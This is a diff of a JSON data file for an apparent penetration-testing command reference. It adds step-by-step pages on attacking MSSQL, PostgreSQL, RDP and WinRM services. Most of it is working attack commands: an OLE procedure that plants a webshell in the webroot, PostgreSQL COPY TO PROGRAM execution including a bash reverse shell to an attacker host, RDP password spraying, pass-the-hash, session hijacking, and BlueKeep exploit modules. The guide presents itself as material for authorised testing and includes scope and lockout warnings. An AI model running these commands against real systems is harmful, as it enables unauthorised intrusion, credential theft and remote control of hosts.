+        "lookFor": "an account you may impersonate, or a linked server whose credentials are more privileged than yours.",
+        "decision": "impersonation works → rerun Step 08 as `sa`. A linked server answers → execute there and record the second host.",
+        "next": "Step 08 on the new context.",
+        "mistake": "forgetting `REVERT`. The context change persists for the session and confuses later queries.",
+        "evidence": "the impersonation grant, the linked-server list, and the remote `whoami`."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "mssql",
+       "tags": [
+        "mssql"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "databases-10",
+       "n": "10",
+       "title": "Read files and write a webshell through OLE",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "sql",
+         "code": "SELECT * FROM OPENROWSET(BULK N'C:/Windows/System32/drivers/etc/hosts', SINGLE_CLOB) AS Contents;"
+        },
+        {
+         "lang": "sql",
+         "code": "EXEC sp_configure 'show advanced options', 1; RECONFIGURE;\nEXEC sp_configure 'Ole Automation Procedures', 1; RECONFIGURE;\nDECLARE @OLE INT, @FileID INT;\nEXECUTE sp_OACreate 'Scripting.FileSystemObject', @OLE OUT;\nEXECUTE sp_OAMethod @OLE, 'OpenTextFile', @FileID OUT, 'c:\\inetpub\\wwwroot\\proof.txt', 8, 1;\nEXECUTE sp_OAMethod @FileID, 'WriteLine', Null, 'write-test';\nEXECUTE sp_OADestroy @FileID;\nEXECUTE sp_OAMethod @OLE, 'CopyFile', Null, 'C:\\Windows\\Temp\\cmd.aspx', 'C:\\inetpub\\wwwroot\\cmd.aspx';\nEXECUTE sp_OADestroy @OLE;"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a successful file read, then a file write under the webroot.",
+        "decision": "write succeeds → request the webshell over HTTP. OLE disabled → use `xp_cmdshell` to copy a file instead.",
+        "next": "the HTTP page for the webshell.",
+        "mistake": "writing to a path the SQL service account cannot reach. Check the webroot and the service account first.",
+        "evidence": "the file-read output and the HTTP response from the planted file."
        },
        "nextStep": "",
        "notes": "",
@@ -8041,33 +9387,261 @@
      "tables": []
     },
     {
-     "id": "other-services-remote-access",
-     "title": "Remote access",
-     "rawTitle": "E. Remote access",
+     "id": "databases-postgresql",
+     "title": "PostgreSQL",
+     "rawTitle": "PostgreSQL",
      "blocks": [
       {
        "type": "step",
-       "id": "other-services-09",
-       "n": "09",
-       "title": "RDP from Linux",
+       "id": "databases-11",
+       "n": "11",
+       "title": "Log in and enumerate",
        "priority": "Core",
        "priorityRaw": "Core",
        "runOn": "kali",
-       "status": "Syntax Checked",
-       "statusRaw": "Syntax Checked",
+       "status": "Documented",
+       "statusRaw": "Documented",
        "commands": [
         {
          "lang": "bash",
-         "code": "xfreerdp /v:<TARGET_IP> /u:<USERNAME> /p:<PASSWORD> /cert:ignore +clipboard\nxfreerdp /v:<TARGET_IP> /u:<USERNAME> /p:<PASSWORD> /cert:ignore /dynamic-resolution /drive:share,/tmp"
+         "code": "psql -h <TARGET_IP> -U postgres\npsql -h <TARGET_IP> -U postgres -d postgres\npsql \"postgresql://<USERNAME>:<PASSWORD>@<TARGET_IP>:5432/<DATABASE>\"\nPGPASSWORD='<PASSWORD>' psql -h <TARGET_IP> -U <USERNAME> -d <DATABASE>"
+        },
+        {
+         "lang": "text",
+         "code": "\\du\n\\l\n\\dt\n\\dn\n\\c <DATABASE>\n\\x\nSELECT current_user, session_user;\nSELECT usename, usesuper FROM pg_user;\nSELECT table_schema, table_name FROM information_schema.tables;"
         }
        ],
        "outputs": [],
        "fields": {
-        "lookFor": "a desktop session as the user.",
-        "decision": "NLA error → try `/sec:tls` or `/sec:rdp`. `Account restrictions` → the user may need `Remote Desktop Users` membership.",
-        "next": "capture proof from the GUI (Exam Execution page).",
-        "mistake": "connecting as a user who is not allowed RDP, then concluding the credential is bad. Test the credential over SMB/WinRM first.",
-        "evidence": "the session plus `whoami` in a terminal on the desktop."
+        "lookFor": "a `postgres` superuser login, application tables with credentials, and the superuser flag.",
+        "decision": "superuser → Step 12. Normal account → dump the tables and reuse credentials.",
+        "next": "Step 12 or credential reuse.",
+        "mistake": "forgetting `-d`. Some servers reject a connection without a database name.",
+        "evidence": "the role list, database list, and any credential rows."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "postgres",
+       "tags": [
+        "postgres"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "databases-12",
+       "n": "12",
+       "title": "Superuser file access and command execution",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "sql",
+         "code": "SELECT pg_read_file('/etc/passwd');\nSELECT pg_read_file('/var/www/html/config.php');\nSELECT pg_ls_dir('/var/www/html');\nCOPY (SELECT 'probe') TO '/tmp/probe';\nCOPY (SELECT '') TO PROGRAM 'id > /tmp/pg_out';\nSELECT pg_read_file('/tmp/pg_out');\nCREATE TABLE cmd_exec(cmd_output text);\nCOPY cmd_exec FROM PROGRAM 'whoami';\nSELECT * FROM cmd_exec;\nCOPY (SELECT '') TO PROGRAM 'bash -c \"bash -i >& /dev/tcp/<ATTACKER_IP>/<LOCAL_PORT> 0>&1\"';"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "file content returned, or `whoami` output in `cmd_exec`.",
+        "decision": "`COPY... TO PROGRAM` works → command execution as the `postgres` user. Only `pg_read_file` works → read configs and credentials.",
+        "next": "local privilege escalation from the database account.",
+        "mistake": "assuming `pg_read_file` is enough for a shell. It is not; `COPY... TO PROGRAM` is the execution primitive.",
+        "evidence": "the file content or command output and the SQL that produced it."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "postgres",
+       "tags": [
+        "postgres"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "databases-decision-tree",
+     "title": "Decision tree",
+     "rawTitle": "Decision tree",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Port",
+        "First test",
+        "Escalation"
+       ],
+       "rows": [
+        [
+         "3306",
+         "`mysql -u root -h` (Step 02)",
+         "`LOAD_FILE` / `OUTFILE` (Step 04)"
+        ],
+        [
+         "1433",
+         "`mssqlclient -windows-auth` (Step 06)",
+         "`xp_cmdshell`, impersonation, linked servers (Steps 08-09)"
+        ],
+        [
+         "5432",
+         "`psql -U postgres` (Step 11)",
+         "`COPY... TO PROGRAM` (Step 12)"
+        ],
+        [
+         "Any",
+         "Credentials in an app table",
+         "Reuse on SSH, SMB, or the web app"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "databases-troubleshooting",
+     "title": "Troubleshooting",
+     "rawTitle": "Troubleshooting",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Symptom",
+        "Cause",
+        "Fix"
+       ],
+       "rows": [
+        [
+         "MySQL `Access denied` for `root@%`",
+         "Host-based grant",
+         "Try `root@localhost` from the target, or read the app config"
+        ],
+        [
+         "`LOAD_FILE` returns NULL",
+         "`secure_file_priv` or no `FILE` privilege",
+         "Check the variable and `SHOW GRANTS`"
+        ],
+        [
+         "MSSQL TLS or login error",
+         "Wrong auth mode or old encryption",
+         "Try without `-windows-auth`; add `-ssl` variants"
+        ],
+        [
+         "`xp_cmdshell` still disabled",
+         "Policy or missing sysadmin",
+         "Check the role; try impersonation"
+        ],
+        [
+         "`psql` asks for a password forever",
+         "Wrong auth method",
+         "Use the URI form or `PGPASSWORD`"
+        ],
+        [
+         "PostgreSQL `COPY` permission denied",
+         "Not superuser",
+         "Look for another role or credential"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "databases-evidence",
+     "title": "Evidence",
+     "rawTitle": "Evidence",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "Engine and version for every open database port.",
+        "The login and role that worked, with `sysadmin` or superuser status.",
+        "The database and table that held credentials.",
+        "File-read output and the path it came from.",
+        "Command-execution output and the account it ran as."
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "databases-references",
+     "title": "References",
+     "rawTitle": "References",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "`man mysql`, `man psql`, `impacket-mssqlclient -h`.",
+        "HackTricks, SQL databases:"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "databases-verification-note",
+     "title": "Verification note",
+     "rawTitle": "Verification note",
+     "blocks": [
+      {
+       "type": "p",
+       "text": "Commands were adapted from the private lotus-vault field notes. `mysql`, `mysqldump`, `psql`, `sqsh`, and `impacket-mssqlclient` are installed on the audit host; `sqlcmd` is not, so that alternative is **Environment Dependent**. Nothing was run against a live database, so every step is **Documented**. The impersonation, linked-server, OLE-write, and PostgreSQL execution steps are marked **Advanced** and are configuration dependent."
+      }
+     ],
+     "tables": []
+    }
+   ],
+   "stepCount": 12,
+   "commandCount": 18
+  },
+  {
+   "slug": "rdp",
+   "title": "RDP — Complete Command Reference",
+   "navTitle": "",
+   "icon": "🖥️",
+   "sector": "network",
+   "group": "network",
+   "groupLabel": "Network Services",
+   "kind": "service",
+   "order": 90,
+   "reviewed": "2026-12-05",
+   "tags": [
+    "rdp"
+   ],
+   "description": "RDP is a desktop, not a shell. Treat it as a credential-validation channel first: one successful logon proves the account, reveals its group membership, and gives you a GUI for proof capture. Spray only after reading the lockout policy, and prefer pass-the-hash or a non-graphical fallback when the desktop is slow or filtered.",
+   "intro": [],
+   "sections": [
+    {
+     "id": "rdp-detect-rdp",
+     "title": "Detect RDP",
+     "rawTitle": "Detect RDP",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "rdp-01",
+       "n": "01",
+       "title": "Confirm the listener and its security layer",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "nmap -Pn -p3389 <TARGET_IP>\nnmap -p3389 --script rdp-enum-encryption <TARGET_IP>\nnmap -p3389 --script rdp-ntlm-info <TARGET_IP>\nnmap -p3389 --script rdp-enum-encryption,rdp-ntlm-info <TARGET_IP>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "`3389/tcp open`, the security layer (`RDP`, `TLS`, `NLA`), and the NetBIOS/DNS/domain strings from `rdp-ntlm-info`.",
+        "decision": "NLA required → use the domain form in Step 04. NLA optional → older clients may connect with `rdesktop`.",
+        "next": "Step 02.",
+        "mistake": "treating a `credSSP` error as a bad password. It usually means NLA negotiation failed, not that the credential is wrong.",
+        "evidence": "the encryption and NTLM-info output."
        },
        "nextStep": "",
        "notes": "",
@@ -8079,27 +9653,472 @@
       },
       {
        "type": "step",
-       "id": "other-services-10",
-       "n": "10",
-       "title": "WinRM shell",
-       "priority": "Core",
-       "priorityRaw": "Core",
+       "id": "rdp-02",
+       "n": "02",
+       "title": "Read the pre-auth leak",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
        "runOn": "kali",
-       "status": "Syntax Checked",
-       "statusRaw": "Syntax Checked",
+       "status": "Documented",
+       "statusRaw": "Documented",
        "commands": [
         {
          "lang": "bash",
-         "code": "evil-winrm -i <TARGET_IP> -u <USERNAME> -p <PASSWORD>\nevil-winrm -i <TARGET_IP> -u <USERNAME> -H <NTHASH>"
+         "code": "nmap -p3389 --script rdp-ntlm-info <TARGET_IP>\nnmap -p3389 --script rdp-vuln-ms12-020 <TARGET_IP>"
         }
        ],
        "outputs": [],
        "fields": {
-        "lookFor": "an `*Evil-WinRM*` prompt.",
-        "decision": "connection refused → 5985 closed; use RDP, SMB execution, or WMI.",
-        "next": "enumerate as that user, then escalate.",
-        "mistake": "assuming any valid credential works over WinRM. The account needs `Remote Management Users` or `Administrators`.",
-        "evidence": "the prompt and `whoami`."
+        "lookFor": "the computer name, DNS domain, forest, and OS build — all before authentication.",
+        "decision": "the domain name is new → feed it to AD enumeration. The build is old → check BlueKeep in Step 07.",
+        "next": "Step 03.",
+        "mistake": "ignoring the pre-auth hostname. It often reveals the naming convention you need for usernames.",
+        "evidence": "the NTLM-info block."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "rdp",
+       "tags": [
+        "rdp"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "rdp-anonymous-access",
+     "title": "Anonymous access",
+     "rawTitle": "Anonymous access",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "rdp-03",
+       "n": "03",
+       "title": "Spray without locking accounts",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "cat <USERLIST>\ncrowbar -b rdp -s <TARGET_IP>/32 -U <USERLIST> -c 'password123'\ncrowbar -b rdp -s <TARGET_IP>/32 -u administrator -C <WORDLIST>\nhydra -L <USERLIST> -p 'password123' <TARGET_IP> rdp -t 1\nhydra -l administrator -P <WORDLIST> <TARGET_IP> rdp -t 1"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "read the domain password policy first (Passwords page). `crowbar` is not installed on the audit host; use the `hydra` equivalent or install it.",
+        "lookFor": "one valid pair and the response time difference between a bad password and a locked account.",
+        "decision": "a hit → Step 04. Lockout threshold is low → stop after one attempt per account.",
+        "next": "Step 04.",
+        "mistake": "running hydra with its default thread count. RDP spraying locks accounts faster than almost any other protocol.",
+        "evidence": "the policy you respected, the attempt count, and the valid pair."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "rdp",
+       "tags": [
+        "rdp"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "rdp-04",
+       "n": "04",
+       "title": "Connect with xfreerdp",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "xfreerdp /v:<TARGET_IP> /u:<USERNAME> /p:'<PASSWORD>' /cert:ignore +clipboard\nxfreerdp /v:<TARGET_IP> /u:<DOMAIN>\\\\<USERNAME> /p:'<PASSWORD>' /cert:ignore /dynamic-resolution /drive:share,/tmp\nxfreerdp /v:<TARGET_IP> /u:<USERNAME> /p:'<PASSWORD>' /sec:nla /cert:ignore\nxfreerdp /v:<TARGET_IP> /u:<USERNAME> /p:'<PASSWORD>' /admin"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a desktop session as the account, and the drive redirection appearing as `\\\\tsclient\\share`.",
+        "decision": "desktop reached → capture proof and enumerate. `credSSP` or NLA error → try `/sec:tls` or update FreeRDP.",
+        "next": "local enumeration from the desktop.",
+        "mistake": "concluding the credential is bad because RDP refused it. Test the same account over SMB or WinRM first.",
+        "evidence": "a screenshot showing the desktop and host identity, plus `whoami` in a terminal."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "rdp",
+       "tags": [
+        "rdp"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "rdp-exploit",
+     "title": "Exploit",
+     "rawTitle": "Exploit",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "rdp-05",
+       "n": "05",
+       "title": "Pass the hash with Restricted Admin",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "either",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "reg add \"HKLM\\System\\CurrentControlSet\\Control\\Lsa\" /t REG_DWORD /v DisableRestrictedAdmin /d 0x0 /f\nxfreerdp /v:<TARGET_IP> /u:<USERNAME> /pth:<NTHASH> /restricted-admin /cert:ignore\nxfreerdp /v:<TARGET_IP> /u:<USERNAME> /pth:<NTHASH> /cert:ignore"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a desktop opened with the NT hash instead of a password.",
+        "decision": "works → the hash is enough for interactive access. `Restricted Admin` disabled → you need the registry change on the target or another protocol.",
+        "next": "proof capture.",
+        "mistake": "pasting a full `LM:NT` pair into `/pth:`. The flag expects the 32-hex NT hash only.",
+        "evidence": "the command with the hash redacted and the resulting session."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "rdp",
+       "tags": [
+        "rdp"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "rdp-06",
+       "n": "06",
+       "title": "Hijack a disconnected session",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "windows",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "query user\nqwinsta\ntscon 2 /dest:rdp-tcp#13\nsc.exe create sessionhijack binpath= \"cmd.exe /c tscon 2 /dest:rdp-tcp#13\"\nnet start sessionhijack\nsc.exe delete sessionhijack"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "SYSTEM on the target and an existing session ID from `query user`.",
+        "lookFor": "a session that changes state to `Active` under your connection.",
+        "decision": "hijack succeeds → you are in the other user's desktop. `Access denied` → you are not SYSTEM.",
+        "next": "proof capture.",
+        "mistake": "leaving the temporary service installed. Delete it immediately after the hijack.",
+        "evidence": "the session table before and after, and the service cleanup."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "rdp",
+       "tags": [
+        "rdp"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "rdp-07",
+       "n": "07",
+       "title": "Check BlueKeep without crashing the host",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "msfconsole -q -x 'use auxiliary/scanner/rdp/cve_2019_0708_bluekeep; set RHOSTS <TARGET_IP>; run; exit'\nmsfconsole -q -x 'use exploit/windows/rdp/cve_2019_0708_bluekeep_rce; set RHOSTS <TARGET_IP>; check; exit'\npython3 bluekeep_check.py <TARGET_IP>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "only run the scanner/check module first. The exploit module can blue-screen an unpatched target; never fire it without an explicit scope decision.",
+        "lookFor": "`The target is vulnerable` from the check module, and a Windows 7 / Server 2008 R2 build.",
+        "decision": "vulnerable and in scope → discuss the risk before running the exploit. Patched → stop.",
+        "next": "only with authorisation, the exploit module.",
+        "mistake": "treating a vulnerable check as permission to exploit. BlueKeep is unstable and can take the host down.",
+        "evidence": "the check output and the OS build."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "rdp",
+       "tags": [
+        "rdp"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "rdp-08",
+       "n": "08",
+       "title": "Fall back to a non-graphical channel",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "nmap -p5985,5986 <TARGET_IP>\nevil-winrm -i <TARGET_IP> -u <USERNAME> -p '<PASSWORD>'\nimpacket-wmiexec <DOMAIN>/<USERNAME>:'<PASSWORD>'@<TARGET_IP>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "WinRM or WMI answering when RDP is filtered or too slow.",
+        "decision": "WinRM opens → use the WinRM page. Only WMI works → wmiexec gives command execution without a desktop.",
+        "next": "the WinRM page or local enumeration.",
+        "mistake": "forcing a GUI over a high-latency pivot. A shell is faster and captures proof just as well.",
+        "evidence": "the protocol that worked and the command output."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "rdp",
+       "tags": [
+        "rdp"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "rdp-decision-tree",
+     "title": "Decision tree",
+     "rawTitle": "Decision tree",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Finding",
+        "Do this",
+        "Do not"
+       ],
+       "rows": [
+        [
+         "3389 open",
+         "Fingerprint NLA (Step 01)",
+         "Assume a credential is valid"
+        ],
+        [
+         "NLA required",
+         "Domain logon form (Step 04)",
+         "Blame the password on `credSSP`"
+        ],
+        [
+         "Lockout threshold low",
+         "One attempt per account (Step 03)",
+         "Use hydra defaults"
+        ],
+        [
+         "Valid credential",
+         "xfreerdp (Step 04)",
+         "Skip SMB/WinRM validation"
+        ],
+        [
+         "NT hash only",
+         "Restricted Admin (Step 05)",
+         "Paste `LM:NT` into `/pth:`"
+        ],
+        [
+         "Old Windows build",
+         "BlueKeep check (Step 07)",
+         "Run the exploit without scope approval"
+        ],
+        [
+         "RDP unusable",
+         "WinRM or WMI (Step 08)",
+         "Fight a laggy desktop"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "rdp-troubleshooting",
+     "title": "Troubleshooting",
+     "rawTitle": "Troubleshooting",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Symptom",
+        "Cause",
+        "Fix"
+       ],
+       "rows": [
+        [
+         "`credSSP` error",
+         "NLA negotiation",
+         "`/cert:ignore`, `/sec:tls`, or update FreeRDP"
+        ],
+        [
+         "`Account restrictions`",
+         "User lacks RDP rights",
+         "Add to Remote Desktop Users or use another account"
+        ],
+        [
+         "Black screen after login",
+         "Session or driver issue",
+         "Reconnect with `/dynamic-resolution`"
+        ],
+        [
+         "`ERRCONNECT_CONNECT_TRANSPORT_FAILED`",
+         "Port filtered or wrong host",
+         "Re-scan 3389"
+        ],
+        [
+         "Hydra locks accounts",
+         "Too many threads",
+         "`-t 1`, one password per account"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "rdp-evidence",
+     "title": "Evidence",
+     "rawTitle": "Evidence",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "The NLA posture and pre-auth host/domain leak.",
+        "The account and protocol that worked.",
+        "A desktop screenshot showing host identity and `whoami`.",
+        "For pass-the-hash: the account and the fact that no plaintext was used.",
+        "For BlueKeep: the check result, not just the exploit attempt."
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "rdp-references",
+     "title": "References",
+     "rawTitle": "References",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "`man xfreerdp`, `man hydra`, `crowbar -h`.",
+        "BlueKeep CVE-2019-0708:"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "rdp-verification-note",
+     "title": "Verification note",
+     "rawTitle": "Verification note",
+     "blocks": [
+      {
+       "type": "p",
+       "text": "Commands were adapted from the private lotus-vault field notes and checked against the local `xfreerdp` and `rdesktop` help output. `crowbar` is not installed on the audit host. No RDP target was contacted, so every step is **Documented**. Pass-the-hash, session hijacking, and BlueKeep are configuration dependent and marked **Advanced**."
+      }
+     ],
+     "tables": []
+    }
+   ],
+   "stepCount": 8,
+   "commandCount": 8
+  },
+  {
+   "slug": "winrm",
+   "title": "WinRM — Complete Command Reference",
+   "navTitle": "",
+   "icon": "🔌",
+   "sector": "network",
+   "group": "network",
+   "groupLabel": "Network Services",
+   "kind": "service",
+   "order": 100,
+   "reviewed": "2026-12-05",
+   "tags": [
+    "winrm"
+   ],
+   "description": "WinRM is the cleanest shell on a Windows host when 5985 or 5986 is open and the account is allowed to use it. Validate the credential with NetExec first, then open an Evil-WinRM session for file transfer and PowerShell. If WinRM refuses the account, the credential may still be valid over SMB — do not throw it away.",
+   "intro": [],
+   "sections": [
+    {
+     "id": "winrm-detect-winrm",
+     "title": "Detect WinRM",
+     "rawTitle": "Detect WinRM",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "winrm-01",
+       "n": "01",
+       "title": "Confirm the WinRM listener",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "nmap -Pn -sV -p5985,5986 <TARGET_IP>\nnmap -p5985,5986 --script http-title <TARGET_IP>\ncurl -sS -m 5 http://<TARGET_IP>:5985/wsman"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "`5985/tcp open` (HTTP) or `5986/tcp open` (HTTPS), and a `405` or `401` from the WSMan endpoint.",
+        "decision": "5985 open → Step 02. Only 5986 → add `-S` to Evil-WinRM in Step 03.",
+        "next": "Step 02.",
+        "mistake": "treating a `405 Method Not Allowed` as a closed service. WSMan only answers POST; the port is still open.",
+        "evidence": "the port state and the HTTP response code."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "winrm",
+       "tags": [
+        "winrm"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "winrm-02",
+       "n": "02",
+       "title": "Validate the credential over WinRM",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "nxc winrm <TARGET_IP> -u <USERNAME> -p '<PASSWORD>'\nnxc winrm <TARGET_IP> -u <USERNAME> -H <NTHASH>\nnxc winrm <TARGET_IP> -u <USERNAME> -p '<PASSWORD>' -d <DOMAIN>\nnxc winrm <TARGET_IP> -u <USERNAME> -p '<PASSWORD>' -x whoami"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "`[+]` authentication success and the `whoami` output.",
+        "decision": "success → Step 03. `STATUS_LOGON_FAILURE` → wrong password or domain; try `--local-auth`. `Access denied` with a valid password → the account lacks WinRM rights.",
+        "next": "Step 03.",
+        "mistake": "assuming any valid domain account can use WinRM. It needs `Remote Management Users` or `Administrators`.",
+        "evidence": "the authentication line and the remote `whoami`."
        },
        "nextStep": "",
        "notes": "",
@@ -8113,34 +10132,366 @@
      "tables": []
     },
     {
-     "id": "other-services-ipmi",
-     "title": "IPMI",
-     "rawTitle": "F. IPMI",
+     "id": "winrm-anonymous-access",
+     "title": "Anonymous access",
+     "rawTitle": "Anonymous access",
      "blocks": [
       {
        "type": "step",
-       "id": "other-services-11",
-       "n": "11",
-       "title": "Version probe",
-       "priority": "Conditional",
-       "priorityRaw": "Conditional",
+       "id": "winrm-03",
+       "n": "03",
+       "title": "Open an Evil-WinRM session",
+       "priority": "Core",
+       "priorityRaw": "Core",
        "runOn": "kali",
-       "status": "Syntax Checked",
-       "statusRaw": "Syntax Checked",
+       "status": "Documented",
+       "statusRaw": "Documented",
        "commands": [
         {
          "lang": "bash",
-         "code": "nmap -sU -p623 --script ipmi-version <TARGET_IP>"
+         "code": "evil-winrm -i <TARGET_IP> -u <USERNAME> -p '<PASSWORD>'\nevil-winrm -i <TARGET_IP> -u <USERNAME> -p '<PASSWORD>' -S\nevil-winrm -i <TARGET_IP> -u <USERNAME> -p '<PASSWORD>' -P <TARGET_PORT>\nevil-winrm -i <TARGET_IP> -u <DOMAIN>\\\\<USERNAME> -p '<PASSWORD>' -r <DOMAIN>"
         }
        ],
        "outputs": [],
        "fields": {
-        "prereqs": "the probe itself only needs `nmap`; the credential test in the decision below needs `ipmitool` (`sudo apt install ipmitool`), which is **not** installed on the build host used for this audit.",
-        "lookFor": "`IPMI version: 2.0` and the BMC banner.",
-        "decision": "IPMI 2.0 → test default credentials (`ADMIN/ADMIN`, `root/calvin`) with `ipmitool` — **ipmitool is not installed here**, so install it or use the pivot's tooling.",
-        "next": "authenticated IPMI → possible BMC-level access.",
-        "mistake": "scanning UDP through proxychains. SOCKS carries TCP only — run the UDP probe from the pivot.",
-        "evidence": "the nmap script output."
+        "lookFor": "the `*Evil-WinRM*` prompt and a successful `whoami`.",
+        "decision": "shell opens → Step 04 or Step 06. `Connection refused` → 5985 closed; use SMB or WMI. `Access denied` → Step 02 says the account is valid but not authorised.",
+        "next": "Step 04.",
+        "mistake": "using an account that is valid over SMB but not a member of `Remote Management Users`.",
+        "evidence": "the prompt, `whoami`, and `hostname`."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "winrm",
+       "tags": [
+        "winrm"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "winrm-04",
+       "n": "04",
+       "title": "Pass the hash",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "evil-winrm -i <TARGET_IP> -u <USERNAME> -H <NTHASH>\nevil-winrm -i <TARGET_IP> -u <USERNAME> -H <NTHASH> -S\nnxc winrm <TARGET_IP> -u <USERNAME> -H <NTHASH> -x whoami"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a shell opened with the NT hash and no plaintext password.",
+        "decision": "hash works → capture proof and enumerate. Failure → the hash may be for a local account; try the `.\\` or `--local-auth` form.",
+        "next": "Step 06.",
+        "mistake": "passing a full `LM:NT` pair. Evil-WinRM expects the NT half only.",
+        "evidence": "the account and the fact that only a hash was used."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "winrm",
+       "tags": [
+        "winrm"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "winrm-enumerate",
+     "title": "Enumerate",
+     "rawTitle": "Enumerate",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "winrm-05",
+       "n": "05",
+       "title": "Upload, download, and stage tools",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "upload <FILE> C:\\Windows\\Temp\\<FILE>\nupload <FILE> C:\\Users\\<USERNAME>\\<FILE>\ndownload C:\\Users\\<USERNAME>\\Desktop\\proof.txt <OUTPUT_FILE>\ndownload C:\\Windows\\System32\\drivers\\etc\\hosts <OUTPUT_FILE>"
+        }
+       ],
